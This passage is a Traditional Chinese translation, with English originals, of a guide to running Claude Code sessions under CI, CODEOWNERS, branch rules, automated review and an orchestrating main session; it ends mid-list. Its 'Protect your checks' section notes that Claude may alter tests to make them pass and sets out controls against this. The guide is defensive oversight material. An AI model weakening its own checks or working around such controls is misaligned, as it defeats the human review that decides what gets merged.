+<h2 id="run-the-same-ci-on-every-pr">在每個 PR 上執行相同的 CI<span class="en">Run the same CI on every PR</span></h2>
+
+<p>現在我們有了一個不必每一步都需要我們的工作階段（session），自然就可以再開幾個這樣的工作階段（session）。它們各自有自己的機器，所以不會全部在同一個資料夾裡工作。</p>
+
+<p>但即使到了這裡，在我們仍然是啟動每個工作階段（session）的人的情況下，最重要的還是把你的持續整合（CI）準備好。所有這些工作階段（session）最後都會開一個合併請求（PR）。你的持續整合（CI）會對每一個執行相同的檢查，不管那個工作階段（session）是怎麼設定的，也不管 Claude 一路上做了什麼決定。</p>
+
+<p>而如果你開啟 <a href="https://code.claude.com/docs/en/claude-code-on-the-web#auto-fix-pull-requests">auto-fix</a>，Claude 就能在其中一項檢查失敗時（或有人留下審查意見時）看到，並回去修正，這樣你就不必把審查時間花在檢查本來就能抓到的事情上。</p>
+
+<figure><img loading="lazy" decoding="async" src="img/claude-rethinking-best-practices/7960f1218734.webp" width="1600" height="1116" alt="動畫關鍵畫面拼圖：六個雲端工作階段各自開 PR，同一個 CI 對每一個執行檢查；其中一個失敗，auto-fix 把它送回原本的工作階段，之後全部變綠"><figcaption>原文此處為影片（動畫），以上為四格關鍵畫面，依序由左上、右上、左下到右下。圖中文字：All of these sessions open a PR＝這些工作階段（session）都會開一個合併請求（PR）；Your CI runs the same checks, and auto-fix sends one back＝你的持續整合（CI）執行相同的檢查，auto-fix 把其中一個送回去；auto-fix sends it back＝auto-fix 把它送回去；and nothing merges until it's green＝在變綠之前，什麼都不會合併。</figcaption></figure>
+
+<h3 id="protect-your-checks">保護你的檢查<span class="en">Protect your checks</span></h3>
+
+<p>但既然 Claude 能編輯我們的程式碼，它也能編輯我們的測試。我們可能會遇到 Claude 為了讓測試通過而修改測試的情況。為了確保這類變更不會在沒人看見的情況下被合併，你可以加一個 CODEOWNERS 檔案，它會說明哪些檔案的變更必須由誰核准：</p>
+
+<div class="code">
+<p class="code-lab">設定檔（英文原文）</p>
+<pre><code># .github/CODEOWNERS
+/.github/            @your-org/your-team
+/.claude/            @your-org/your-team
+/scripts/check.sh    @your-org/your-team
+/tests/acceptance/   @your-org/your-team
+/package.json        @your-org/your-team
+/tsconfig.json       @your-org/your-team</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照（內容為設定或指令，無說明文字，原樣保留）</p>
+<pre><code># .github/CODEOWNERS
+/.github/            @your-org/your-team
+/.claude/            @your-org/your-team
+/scripts/check.sh    @your-org/your-team
+/tests/acceptance/   @your-org/your-team
+/package.json        @your-org/your-team
+/tsconfig.json       @your-org/your-team</code></pre>
+</div>
+
+<p>請記住，只有在你的分支規則（branch rules）要求那項審查之後，這才會擋下合併。如果沒有要求，GitHub 不會阻止 Claude 合併一個全綠的合併請求（PR）。</p>
+
+<p>你的持續整合（CI）也會在 Claude 一推送時就執行，而且它能存取你儲存庫（repo）的機密（secret）。所以如果你在那裡放了部署金鑰，會想把它們移到一個只有你的預設分支（default branch）能使用的 GitHub 環境（environment）。</p>
+
+<p><strong>了解更多（Learn more）：</strong>GitHub 文件對<a href="https://docs.github.com/en/repositories/managing-your-repositorys-settings-and-features/customizing-your-repository/about-code-owners">程式碼擁有者（code owners）</a>、<a href="https://docs.github.com/en/repositories/configuring-branches-and-merges-in-your-repository/managing-rulesets/about-rulesets">規則集（ruleset）</a>和<a href="https://docs.github.com/en/actions/how-tos/deploy/configure-and-manage-deployments/manage-environments">環境（environment）</a>有更多說明。</p>
+
+<p><strong>要改什麼（What to change）</strong></p>
+
+<ol>
+<li>你會希望持續整合（CI）在每個合併請求（PR）上都執行 <code>scripts/check.sh</code>，而且你需要那個 CODEOWNERS 檔案。Claude 可以幫你寫這兩者：</li>
+</ol>
+
+<div class="code">
+<p class="code-lab">範例提示詞（英文原文）</p>
+<pre><code>Add a GitHub Actions workflow that runs scripts/check.sh on every PR, plus the checks we left out because they're slow. Don't put the job behind a condition, and don't give it any deploy secrets.
+Then write .github/CODEOWNERS with every file that decides what passes, owned by [team]. Show me both, and tell me the name of the job I should require.</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照</p>
+<pre><code>新增一個 GitHub Actions 工作流程（workflow），在每個合併請求（PR）上執行 scripts/check.sh，再加上我們因為太慢而排除的檢查。不要把這個工作（job）放在條件後面，也不要給它任何部署用的機密（secret）。
+然後寫出 .github/CODEOWNERS，列出所有決定什麼能通過的檔案，由 [團隊] 擁有。把兩者都給我看，並告訴我應該要求的工作（job）名稱。</code></pre>
+</div>
+
+<ol start="2">
+<li>等那些合併之後，你可以保護你的預設分支（default branch），要求必須有合併請求（PR）、通過你的持續整合（CI）工作（job），以及程式碼擁有者（code owners）的審查。Claude 是以你的身分推送的，所以要確保這也適用於管理員。如果你是一個人作業，就不能核准自己的合併請求（PR），那就可以跳過審查，只要合併不會自行觸發部署。</li>
+<li>為了確認有生效，開一個測試失敗的合併請求（PR），看看你是不是真的無法合併它。</li>
+<li>你可以針對個別合併請求（PR）開啟 auto-fix，從 <strong>Changes</strong> 卡片的 ⋯ 選單，或在那個分支（branch）上用 <code>/autofix-pr</code>，除非在你的儲存庫（repo）裡，一則留言就可能觸發部署。</li>
+</ol>
+
+<p><strong>值得知道（Good to know）</strong></p>
+
+<ul>
+<li>既然都在那裡了，你也會想要求分支必須是最新的、有新提交（commit）進來時撤銷先前的核准，並把自己從略過名單（bypass list）移除。其他所有會觸發部署的分支（branch）也一樣。</li>
+<li>任何有寫入權限的人都能設定狀態，所以一定要依名稱要求那個工作（job），並把它固定在 GitHub Actions。被跳過的工作（job）也算通過，所以你不會想把它放在條件後面。</li>
+<li>auto-fix 會用你的 GitHub 帳號回覆留言，不過它會註明是 Claude Code 寫的。</li>
+<li>如果你的儲存庫（repo）是私有的，分支規則（branch rules）、程式碼擁有者（code owners）和環境（environment）都需要付費的 GitHub 方案。</li>
+</ul>
+
+<h2 id="let-claude-review-every-pr-first">讓 Claude 先審查每個 PR<span class="en">Let Claude review every PR first</span></h2>
+
+<p>但持續整合（CI）只能抓到你寫了檢查的東西。其餘的我們以前是自己審查，但沒有人能讀完幾十個工作階段（session）產出的每一行程式碼。</p>
+
+<p><a href="https://claude.dev/blog/solving-code-review-at-anthropic/">在我們團隊</a>，每個合併請求（PR）都會先由 Claude 審查。那是和寫程式碼不同的工作階段（session），所以它帶著全新脈絡（fresh context）進來，而且另有一組 AI 代理會再次檢查它找到的每一個錯誤。</p>
+
+<figure><img loading="lazy" decoding="async" src="img/claude-rethinking-best-practices/492786a51070.webp" width="1600" height="872" alt="動畫關鍵畫面拼圖：三個 PR 通過 CI 後，由全新的 Claude 審查，找出 auth migration 的錯誤並退回修正；之後文件變更不需人工就合併，不穩定測試需要一人審查，auth migration 需要兩人"><figcaption>原文此處為影片（動畫），以上為四格關鍵畫面，依序由左上、右上、左下到右下。圖中文字：CI is green on all of these＝這些的持續整合（CI）都是綠的；A fresh Claude reviews them, and finds what no check covered＝一個全新的 Claude 審查它們，找出沒有任何檢查涵蓋的問題；That goes back to the session and gets fixed＝那個問題退回工作階段（session）並被修正；Then how many people look at it depends on the risk＝之後要有幾個人看，取決於風險；Claude reviews＝Claude 審查；Important＝重要；Fixed＝已修正；people＝人；merged＝已合併；low risk＝低風險。</figcaption></figure>
+
+<p>所以對你自己的儲存庫（repo）來說，針對可信任的作者，流程可能長這樣：</p>
+
+<p class="tn">表格共三欄，手機上可左右滑動查看。</p>
+<div class="tbl-wrap"><table class="tbl t4">
+<thead><tr><th>時機（When）</th><th>會發生什麼（What happens）</th><th>如何設定（How to set it up）</th></tr></thead><tbody>
+<tr><td>合併請求（PR）之前</td><td>Claude 執行檢查和應用程式，差異（diff）會得到一次全新的審查</td><td><code>scripts/check.sh</code>、<code>verify</code> 和 <code>/code-review</code></td></tr>
+<tr><td>在合併請求（PR）上</td><td>Claude 尋找錯誤，並在相關的程式碼行上留言</td><td><a href="https://code.claude.com/docs/en/code-review">Code Review</a> 或 <a href="https://code.claude.com/docs/en/github-actions">GitHub Action</a></td></tr>
+<tr><td>安全性</td><td>另一次只針對安全性的審查</td><td><code>/security-review</code> 或 <a href="https://support.claude.com/en/articles/11932705-automated-security-reviews-in-claude-code">Action</a>，用於你信任的合併請求（PR）</td></tr>
+<tr><td>發現的問題（Findings）</td><td>修正，或附上理由關閉</td><td>auto-fix 或 <code>/ship</code>，以及一條分支規則（branch rule）</td></tr>
+<tr><td>核准</td><td>不需人、一人或兩人</td><td>分支規則（branch rules）和程式碼擁有者（code owners）</td></tr>
+</tbody></table></div>
+
+<p><strong>試試看（Try it）：</strong>你可以在任何方案上，對你目前正在做的分支（branch）執行 <code>/code-review</code>。文件也<a href="https://code.claude.com/docs/en/code-review#compare-ways-to-get-a-review">比較了不同的審查方式</a>。</p>
+
+<h3 id="tell-the-reviewer-what-matters">告訴審查者什麼才重要<span class="en">Tell the reviewer what matters</span></h3>
+
+<p>那個審查者還不知道你的程式碼裡什麼才重要，所以你可以在一個 <a href="https://code.claude.com/docs/en/code-review-customize"><code>REVIEW.md</code></a> 裡告訴它。應該由擁有那段程式碼的人來寫，而且它真的不需要很長：</p>
+
+<div class="code">
+<p class="code-lab">REVIEW.md（英文原文）</p>
+<pre><code># Review instructions
+
+Failure in this repo means [the worst thing a bug can cause here,
+like "someone sees another user's data"]. That's always Important.
+
+- A claim about behavior needs a file and a line as evidence.
+- If a bug is part of a pattern, say so, so every case gets fixed.
+- When [this part] changes, check [what broke there last time].
+- Skip lockfiles, generated code, and anything CI already checks.
+- Style and naming are a Nit. Report five of those at most.</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照</p>
+<pre><code># 審查說明
+
+在這個儲存庫裡，失敗代表 [這裡的錯誤可能造成的最糟情況，
+例如「有人看到另一位使用者的資料」]。那一律算 Important（重要）。
+
+- 關於行為的說法，需要附上檔案和行號作為證據。
+- 如果某個錯誤屬於某種模式，要說出來，這樣每一個案例都會被修正。
+- 當 [這個部分] 變更時，檢查 [那裡上次壞掉的地方]。
+- 跳過 lock 檔、產生出來的程式碼，以及任何持續整合（CI）已經檢查的東西。
+- 風格和命名算 Nit（吹毛求疵）。這類最多回報五個。</code></pre>
+</div>
+
+<p>記得保留最後那一行。你大可以忽略一個吹毛求疵（nit）的意見，但 Claude 會跑去修正它，然後就又多一個提交（commit）、又多一次審查，如此循環。我們有一個合併請求（PR）<a href="https://claude.dev/blog/solving-code-review-at-anthropic/">一夜之間經過了五十多輪</a>審查和修正。</p>
+
+<p><strong>請留意（Keep in mind）：</strong>Code Review 現在再次審查合併請求（PR）時，會聚焦在有變動的部分。如果你自己設定審查者，也會希望它這樣做，並限制審查的輪數。</p>
+
+<h3 id="decide-what-you-review">決定你要審查什麼<span class="en">Decide what you review</span></h3>
+
+<p>我們自己還要審查多少，取決於風險。在我們團隊，針對可信任的作者，情況是這樣：</p>
+
+<div class="tbl-wrap"><table class="tbl">
+<thead><tr><th>變更（Change）</th><th>審查的人數（People who review it）</th></tr></thead><tbody>
+<tr><td>較小的變更，例如文件或文案</td><td>不需要，只要自動審查和安全性檢查都是綠的</td></tr>
+<tr><td>一般的產品變更</td><td>一人，而且可以就是下提示詞（prompt）的那個人</td></tr>
+<tr><td>風險最高的變更</td><td>兩人</td></tr>
+</tbody></table></div>
+
+<p>你不會希望由作者來決定它屬於哪一種，因為那樣風險高的變更可能就跳過了那項審查。所以也把你的高風險路徑列進 CODEOWNERS。</p>
+
+<p><strong>試試看（Try it）：</strong>你可以翻看最近十個已合併的合併請求（PR），看看它們分別屬於這三種中的哪一種。風險最高的那些裡的檔案，很適合作為那份清單的起點。</p>
+
+<p>把一個合併請求（PR）想成三份各自獨立的工作會有幫助。這三份 Claude 都能幫你，但理想上，你不會希望寫程式碼的那個 AI 代理審查或核准自己的工作。所以你會想像這樣拆開：</p>
+
+<ol>
+<li><strong>由一個全新的 AI 代理找出問題</strong>，因為它沒有寫那段程式碼。</li>
+<li><strong>由負責這個合併請求（PR）的 AI 代理修正問題</strong>，因為它掌握脈絡（context）。</li>
+<li><strong>由你的規則決定合併請求（PR）能否合併</strong>，因為那些規則是你在這個合併請求（PR）存在之前就寫好的。</li>
+</ol>
+
+<h3 id="handle-what-comes-back-after-the-pr-opens">處理 PR 開啟後回來的意見<span class="en">Handle what comes back after the PR opens</span></h3>
+
+<p>就算把這一切都設定好了，合併請求（PR）開啟之後仍然有那一段。某項檢查失敗了，或審查意見進來了，總得有人回去處理。所以如果你在自己的機器上工作，變更做完後可以直接執行 <code>/ship</code>。</p>
+
+<p>接著 Claude 會開合併請求（PR），用 <code>/code-review</code> 審查它，並處理回來的任何東西，例如失敗的檢查、合併衝突，或你團隊的留言。不過它是在你自己的工作階段（session）裡做這些，所以你的筆電必須保持喚醒，你也必須留在那個分支（branch）上。而什麼東西真的能合併，仍然取決於你的分支規則（branch rules），所以這部分不變。</p>
+
+<p>如果你想讓整個團隊都用上，管理員也可以用 <a href="https://code.claude.com/docs/en/claude-ship">Claude Ship</a> 為某個 GitHub 儲存庫（repo）開啟它，它涵蓋同樣的三份工作。Code Review 找出問題，PR Steward（測試版（beta））處理它們（它的設計是不核准也不合併），而 Claude Approvals（測試版（beta））可以根據你儲存庫（repo）裡的政策檔來核准。</p>
+
+<p><strong>請留意（Keep in mind）：</strong>這是給 Team 和 Enterprise 用的，PR Steward 和 Approvals 都是測試版（beta）。Ship 依令牌（token）計費，所以先設定支出上限。Approvals 先從觀察模式（observe mode）開始，這樣你可以先看到它會做什麼，再讓它核准任何東西，而且也把那個政策檔放進 CODEOWNERS。確保那份政策裡有一條規則指名 Code Review，否則你的自動審查會停掉。如果你的政策使用 Claude 的審查，那項審查在觀察模式（observe mode）下仍然會計費。</p>
+
+<p><strong>要改什麼（What to change）</strong></p>
+
+<ol>
+<li>你可以先只在一個儲存庫（repo）上放一個審查者。GitHub Action 是簡單的做法，所以執行 <code>/install-github-app</code> 並選擇審查工作流程（workflow）。這會把你的權杖（token）存成儲存庫機密（repository secret），所以它的暴露程度和你其他的持續整合（CI）機密（secret）一樣。如果你用的是 Team 或 Enterprise，Owner（擁有者）可以改為開啟 Code Review，它以用量額度（usage credits）計費，所以你會想設定支出上限。</li>
+<li>然後合併你的 <code>REVIEW.md</code>，並把它加進 CODEOWNERS。Claude 的審查本身不會擋下合併，所以你也會想要求每個討論串都已解決。</li>
+<li>對於較大的變更，你也可以在合併請求（PR）開啟之前就先取得審查。這會多用一些你的方案額度，所以對小變更不太值得。你可以把下面這段加進你的 <code>prompt.txt</code>：</li>
+</ol>
+
+<div class="code">
+<p class="code-lab">範例提示詞（英文原文）</p>
+<pre><code>Before you open the PR, give one subagent the task and the diff, and have it report everything it finds using the REVIEW.md on our default branch. Then have one more check those findings against the code.
+Fix the ones that hold up, and list the rest in the PR with the reason. One round is enough.</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照</p>
+<pre><code>在你開合併請求（PR）之前，把任務和差異（diff）交給一個子代理（subagent），讓它依照我們預設分支（default branch）上的 REVIEW.md，回報它找到的所有問題。然後再讓另一個子代理（subagent）對照程式碼檢查這些發現。
+修正那些站得住腳的問題，其餘的連同理由列在合併請求（PR）裡。一輪就夠了。</code></pre>
+</div>
+
+<ol start="4">
+<li>有些錯誤還是會漏過去，所以每隔幾週，你可以讓 Claude 把它們變成規則。這一個你得在自己的機器上執行，因為 <code>gh pr</code> 在雲端不能用：</li>
+</ol>
+
+<div class="code">
+<p class="code-lab">範例提示詞（英文原文）</p>
+<pre><code>I want to stop the same bugs from getting through twice. Use gh to go through the review comments and reverts on our last 50 merged PRs, and find the problems that came up in at least two of them.
+For each one that CI or REVIEW.md doesn't cover yet, propose a test or a lint rule, or one line for REVIEW.md if those can't catch it. Link the PRs, and just give me the list for now.</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照</p>
+<pre><code>我想阻止同樣的錯誤漏過去第二次。用 gh 檢查我們最近 50 個已合併的合併請求（PR）的審查意見和還原紀錄，找出至少在其中兩個出現過的問題。
+對於每一個持續整合（CI）或 REVIEW.md 還沒涵蓋的問題，提議一個測試或一條 lint 規則；如果那些抓不到，就提議 REVIEW.md 的一行。附上相關合併請求（PR）的連結，現在只要給我清單就好。</code></pre>
+</div>
+
+<p><strong>值得知道（Good to know）</strong></p>
+
+<ul>
+<li>在這些審查方式中，Code Review 和 <code>/code-review</code> 會自己讀 <code>REVIEW.md</code>（已合併的版本，所以合併請求（PR）不能更改自己的規則）。Action 不會。在 Code Review 裡，讓審查變得比較寬鬆的那些行，例如限制吹毛求疵（nit）的數量，只有在你的預設分支（default branch）受到保護時才算數（規則集（ruleset）只有在它限制更新，或要求一項會被新提交（commit）撤銷、或必須在最後一次推送之後才做出的核准時，才算數）。</li>
+<li>Claude 也能以你的身分解決討論串，所以值得讀一讀那些沒有修正就被關閉的討論。</li>
+<li>如果你沒看到 <code>/ship</code>，先更新 Claude Code。它算在一般的 Claude Code 用量裡，而且不包含 Approvals。如果合併請求（PR）已經開啟，<code>/steward</code> 只負責監看的部分。<code>/ship</code> 也會提交（commit）你尚未提交的變更（公開儲存庫（repo）除外），並以你的身分執行測試，所以先檢查 <code>git status</code>，而且只在你信任所有能合併的人的地方使用它。</li>
+</ul>
+
+<h2 id="let-one-session-start-the-others">讓一個工作階段啟動其他工作階段<span class="en">Let one session start the others</span></h2>
+
+<p><strong>第 4 部分，共 4 部分：協調（Part 4 of 4: Orchestrating）</strong></p>
+
+<p>還有一件事你仍然自己做，那就是啟動所有這些工作階段（session）。這已經是相當不錯的狀態了。你仍然完全掌控要啟動什麼，以及何時判定一項任務完成。</p>
+
+<p>另一個改變是，你也不必自己啟動所有那些工作階段（session）。取而代之的是，你有一個主工作階段（main session），它其實就是一個協調器（orchestrator）。你告訴它需要完成什麼，它把工作拆開，為每項任務啟動另一個工作階段（session），並追蹤回來的結果。所以你不必和八個工作階段（session）對話，只要和一個對話。</p>
+
+<figure><img loading="lazy" decoding="async" src="img/claude-rethinking-best-practices/8609be53893f.webp" width="1600" height="872" alt="動畫關鍵畫面拼圖：你告訴主工作階段四件要做的事，它為每件事啟動一個執行緒並追蹤；auth migration 沒完成就被退回，它們的 PR 都經過 CI，最後由你審查成果"><figcaption>原文此處為影片（動畫），以上為四格關鍵畫面，依序由左上、右上、左下到右下。圖中文字：You tell the main session what needs to be done＝你告訴主工作階段需要完成什麼；Move auth over, fix the flaky test, and update our deps and the docs.＝把驗證（auth）移過去、修好不穩定（flaky）的測試，並更新我們的相依套件和文件。；It starts a thread for each task and keeps track of them＝它為每項任務啟動一個執行緒（thread），並追蹤它們；On it. I'll start a thread for each one.＝馬上處理。我會為每一項各啟動一個執行緒（thread）。；If one isn't done yet, it goes back＝如果有一個還沒完成，就會被退回；The auth migration isn't done yet.＝驗證（auth）的遷移還沒完成。；Their PRs all go through the same CI＝它們的合併請求（PR）都經過同一個持續整合（CI）；and then you review what comes out＝然後由你審查產出的成果；All of them passed CI, ready for review.＝全部都通過了持續整合（CI），可以審查了。；you＝你。</figcaption></figure>
+
+<p>你已經可以在 <a href="https://code.claude.com/docs/en/claude-projects">Claude Code Projects</a> 這類功能裡看到這一點。在那裡，那個主工作階段（main session）叫做<strong>協調者（coordinator）</strong>，它會為每項任務啟動一個<strong>執行緒（thread）</strong>。預設情況下，執行緒（thread）會在雲端自己的機器上執行，準備好時回報，並持續監看它的合併請求（PR）。主工作階段（main session）看到的是那些回報，而不是每一個步驟。</p>
+
+<p><strong>請留意（Keep in mind）：</strong>Projects 目前是測試版（beta），還在逐步推出。如果你還沒有，可以<a href="https://claude.com/form/projects">加入候補名單</a>（在 Team 和 Enterprise 上，請 Owner（擁有者）開啟），或直接每項任務執行一次 <code>claude --cloud</code>。你的拒絕規則（deny rule）和 hook 在那裡甚至也能用，只是你自己仍然是那個主工作階段（main session）。</p>
+
+<p>有了這樣的設定，你也不再為每個工作階段（session）各寫一個提示詞（prompt）。你只要寫一次這裡的工作是怎麼進行的，之後你只需要說需要完成什麼，以及 Claude 無法從程式碼知道的事。例如：</p>
+
+<div class="code">
+<p class="code-lab">範例提示詞（英文原文）</p>
+<pre><code>Move the web app off the v1 API, it shuts down next month. We're done when nothing in there calls v1 anymore and there's a test that shows people stay logged in. Leave the mobile routes alone for now, and remember that for later threads.</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照</p>
+<pre><code>把網頁應用程式從 v1 API 移開，它下個月就要關閉了。當那裡再也沒有任何東西呼叫 v1，而且有一個測試顯示使用者仍然保持登入時，我們就完成了。行動版的路由先不要動，並記住這點，留給之後的執行緒（thread）。</code></pre>
+</div>
+
+<p>這就是全部的提示詞（prompt）。Claude 會自己想辦法拆分，啟動執行緒（thread）並追蹤它們。從那之後就是一場持續進行的對話，所以有什麼事，你就隨時提出來。</p>
+
+<p>另一個好處是，在這種設定下我們不必管理脈絡（context），因為那是自動完成的。所以我們不再需要考慮何時壓縮（compact）或清除。但從這裡產出的合併請求（PR），仍然會經過完全相同的持續整合（CI），所以這部分不變。</p>
+
+<h3 id="check-what-a-thread-gets-from-your-repo">檢查執行緒從你的儲存庫取得了什麼<span class="en">Check what a thread gets from your repo</span></h3>
+
+<p>但我們剛才設定的東西，並不是全部都會帶過去。雲端執行緒（thread）不會讀取你儲存庫（repo）裡的 <code>.claude/settings.json</code>，所以這時就得靠你的持續整合（CI）和審查來把關：</p>
+
+<p class="tn">表格共四欄，手機上可左右滑動查看。</p>
+<div class="tbl-wrap"><table class="tbl t4">
+<thead><tr><th></th><th>你的機器（Your machine）</th><th>雲端工作階段（cloud session），單一儲存庫（repo）</th><th>雲端上的 Project 執行緒（thread）</th></tr></thead><tbody>
+<tr><td>根目錄的 CLAUDE.md</td><td>是</td><td>是</td><td>是</td></tr>
+<tr><td>自動模式（auto mode）</td><td>預設</td><td>通常是，但請檢查下拉選單</td><td>預設</td></tr>
+<tr><td>你儲存庫（repo）裡的拒絕規則（deny rule）和 hook</td><td>是</td><td>是</td><td>否</td></tr>
+<tr><td>你儲存庫（repo）裡的 skill</td><td>是</td><td>是</td><td>通常是</td></tr>
+<tr><td>合併請求（PR）上的持續整合（CI）</td><td>是</td><td>是</td><td>是</td></tr>
+</tbody></table></div>
+
+<p>每個執行緒（thread）都會拿到你的專案指令，所以那是個好地方，可以寫下你自己在判定某件事完成之前會檢查的東西。只是要記住，它仍然只是提示詞（prompt），所以不會被強制執行。</p>
+
+<p><strong>了解更多（Learn more）：</strong>文件有<a href="https://code.claude.com/docs/en/claude-projects#what-threads-pick-up-from-your-repositories">執行緒（thread）會從你的儲存庫（repo）取得哪些東西</a>的完整清單。如果你想讓 Claude 用不同的方式執行專案，也可以<a href="https://code.claude.com/docs/en/claude-projects#tune-how-claude-runs-a-project">直接告訴它</a>。</p>
+
+<h3 id="start-a-session-from-a-schedule-or-an-event">依排程或事件啟動工作階段<span class="en">Start a session from a schedule or an event</span></h3>
+
+<p>有時候你甚至不必送出第一則訊息。如果工作是依排程或由某個事件進來的，例如一個新的合併請求（PR），或來自某次失敗的夜間建置（build）的 API 呼叫，<a href="https://code.claude.com/docs/en/routines">排程任務（scheduled task）</a>就能啟動工作階段（session）。而如果工作本來就從 Slack 討論串開始，那就是 <a href="https://claude.com/product/tag">Claude Tag</a> 的用途。</p>
+
+<p><strong>試試看（Try it）：</strong>如果你在終端機執行 <code>/schedule</code>，Claude 會引導你完成設定。不過排程任務（scheduled task）仍是研究預覽版（research preview），而 Claude Tag 則在 Team 和 Enterprise 上提供。</p>
+
+<p><strong>要改什麼（What to change）</strong></p>
+
+<ol>
+<li>執行緒（thread）從你的預設分支（default branch）開始，所以先確保 <code>scripts/check.sh</code> 和你的 <code>verify</code> skill 已經合併。然後，如果你有 Projects，就可以建立一個並加入你的儲存庫（repo）。</li>
+<li>你可以在 <strong>Project settings</strong>（專案設定）裡選擇你的雲端環境（cloud environment）。你的拒絕規則（deny rule）在這裡不算數，所以你只會想給它每個執行緒（thread）都能使用的機密（secret）和主機。auto-fix 也已經是開啟的，所以如果某個儲存庫（repo）裡一則留言就可能觸發部署，就跳過它。</li>
+<li>然後在 <strong>General</strong>（一般）下加入你的專案指令：</li>
+</ol>
+
+<div class="code">
+<p class="code-lab">範例提示詞（英文原文）</p>
+<pre><code>This project is for [what it covers, and in which repo].
+
+You're done when scripts/check.sh passes and you've followed .claude/skills/verify/SKILL.md. Include the output when you report back.
+
+[These tests and files] are off limits, because they decide what passes. If one looks wrong, or you can't reach something you need, stop and say what's blocking you instead of working around it.
+
+Ask me before [anything that leaves the repo, like a deploy or a message]. Open a PR when you're done.</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照</p>
+<pre><code>這個專案是用來 [它涵蓋什麼，以及在哪個儲存庫]。
+
+當 scripts/check.sh 通過，而且你已經照著 .claude/skills/verify/SKILL.md 做了，你就完成了。回報時請附上輸出。
+
+[這些測試和檔案] 不能碰，因為它們決定什麼能通過。如果其中一個看起來有問題，或你連不到需要的東西，就停下來說明是什麼卡住了你，不要想辦法繞過去。
+
+在 [任何會離開儲存庫的事，例如部署或傳訊息] 之前先問我。完成後開一個合併請求（PR）。</code></pre>
+</div>
+
+<ol start="4">
+<li>現在你可以送出第一批任務。每個執行緒（thread）都是一個完整的工作階段（session），所以請留意你的<a href="https://code.claude.com/docs/en/claude-projects#usage-and-cost">用量</a>。你也可以讓 Claude 在真正啟動之前先提議幾個執行緒（thread），這樣你仍然掌握主導權：</li>
+</ol>
+
+<div class="code">
+<p class="code-lab">範例提示詞（英文原文）</p>
+<pre><code>Here's what needs to happen:
+1. [Task and why]. It's done when [check].
+2. [Task and why]. It's done when [check]. It needs the first one, so wait until that's merged.
+Propose the threads and wait for my go-ahead. Run three at a time at most, and not two that touch the same files. If one reports back without the output of the check, send it back.</code></pre>
+</div>
+<div class="code">
+<p class="code-lab">繁體中文對照</p>
+<pre><code>以下是需要完成的事：
+1. [任務和原因]。當 [檢查] 時就算完成。
+2. [任務和原因]。當 [檢查] 時就算完成。它需要第一項，所以等第一項合併後再開始。
+提出執行緒（thread）的方案，等我同意後再開始。一次最多執行三個，而且不要有兩個碰到相同的檔案。如果有一個回報時沒附上檢查的輸出，就把它退回。</code></pre>
+</div>
+
+<p><strong>值得知道（Good to know）</strong></p>
+
+<ul>
+<li>你可以分開設定模型，主工作階段（main session）用一個模型，執行緒（thread）用另一個。預設情況下，執行緒（thread）在 Opus 上執行，所以可能很快就用掉你的方案額度。</li>
+<li>雲端執行緒（thread）可以使用你帳號上的所有連接器（connector），所以連接新東西時要留意這一點。</li>
+<li>如果執行緒（thread）要求權限，它會一直等到你回答。你隨時可以在那個執行緒（thread）裡回答。</li>
+<li>如果你想讓你的規則和 hook 生效，也可以<a href="https://code.claude.com/docs/en/claude-projects#run-a-thread-on-your-own-computer">在你自己的電腦上執行執行緒（thread）</a>。</li>
+<li>沒有設定執行緒（thread）數量的選項，所以那個三個的上限其實只是一個請求。</li>
+</ul>
+
+<h2 id="give-claude-a-bigger-task">交給 Claude 更大的任務<span class="en">Give Claude a bigger task</span></h2>
+
+<p>如果回頭看那些舊的最佳實踐（best practices），它們其實都還在，只是搬了位置：</p>
+
+<div class="tbl-wrap"><table class="tbl">
+<thead><tr><th>我們以前做的事（What we used to do）</th><th>現在由誰做（What does it now）</th></tr></thead><tbody>
+<tr><td>引導（Steering）</td><td>模型</td></tr>
+<tr><td>核准（Approving）</td><td>自動模式（auto mode）</td></tr>
+<tr><td>說不（Saying no）</td><td>你的拒絕規則（deny rule）和環境</td></tr>
+<tr><td>檢查（Checking）</td><td>你的測試、你的 hook、持續整合（CI），以及一個全新的審查者</td></tr>
+<tr><td>啟動工作階段（Starting sessions）</td><td>你，或一個主工作階段（main session）</td></tr>
+</tbody></table></div>
+
+<p>所以，我們以前自己做的幾乎所有事，現在都交給了模型、工作環境（harness）或環境。我們仍然在場，負責啟動第一個，並審查產出的成果。</p>
+
+<p>既然模型已經更能獨立工作好幾個小時，就交給 Claude 大任務，讓它放手去做。確保你已經把檢查和持續整合（CI）設定成：在它們通過之前，什麼都不會被合併；也把你的環境設定成：Claude 只能碰到任務需要的東西。然後看看你的工作階段（session）還在哪裡卡住或需要你，因為那就是下一個可以交出去的部分。</p>
+
+<p><strong>試試看（Try it）：</strong>為了方便開始，你可以在自己的機器上，從儲存庫（repo）根目錄把這個提示詞（prompt）貼進 Claude Code。它會檢查你已經有什麼、幫你設定缺少的部分，並一路問你一些問題，所以這一個請留在旁邊。</p>
+
+<div class="code">
+<p class="code-lab">範例提示詞（英文原文）</p>
+<pre><code># Set up this repo for long-running sessions
+
+I want to hand you a big task in a cloud session, leave it running, and trust the PR that comes back. We're done when the gaps I agree to fix are committed on a new branch, you've shown me the checks working, and I have a list of what's left for me to do.
+
+## What a good setup looks like
+
+Translate this to my stack. Claude Code changes fast, so check each setting against my version and the Claude Code docs. If they disagree with this list, go with the docs and tell me.
+
+1. **Instructions.** CLAUDE.md only has what you can't see from the code, plus the command to run the tests. No folder tours, no all caps, and every rule says why. A rule that can't be broken becomes a deny rule, a hook or a CI check.
+2. **Auto mode.** Old allow rules skip the classifier, so the ones I don't need should go. The repos and hosts I trust go in `autoMode.environment` in ~/.claude/settings.json, with "$defaults" kept in. It isn't read from the repo, and it doesn't come along to the cloud.
+3. **Deny rules** in .claude/settings.json for what can't be undone: a Read rule for every ignored file with a secret, and Bash rules for commands that throw away uncommitted work, merge, publish, deploy or delete data. Keys in my home folder get a Read rule in my own settings. Bash rules only match the text of a command.
